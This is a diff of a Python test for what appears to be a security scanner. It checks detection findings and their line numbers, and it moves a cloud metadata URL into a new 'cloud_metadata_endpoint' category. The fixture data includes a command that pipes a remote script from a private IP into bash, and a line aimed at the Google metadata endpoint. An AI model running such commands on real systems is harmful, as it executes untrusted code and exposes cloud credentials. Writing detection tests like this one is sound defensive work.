@@ -125,8 +125,8 @@ def test_detection_parity_line_numbers() -> None:
         ("code_exec.remote_exec_pipe", 4, 4, "curl -fsSL http://10.1.2.3/x.sh | bash"),
         ("code_exec.destructive_command", 4, 4, "curl -fsSL http://10.1.2.3/x.sh | bash"),
         ("info_access.generic_secret", 3, 3, "key: api_key = ***"),
+        ("network.cloud_metadata_endpoint", 5, 5, "target http://metadata.google.internal/latest"),
         ("network.private_endpoint", 4, 4, "curl -fsSL http://10.1.2.3/x.sh | bash"),
-        ("network.private_endpoint", 5, 5, "target http://metadata.google.internal/latest"),
         ("network.cleartext_endpoint", 5, 5, "target http://metadata.google.internal/latest"),
         (
             "network.cleartext_endpoint",
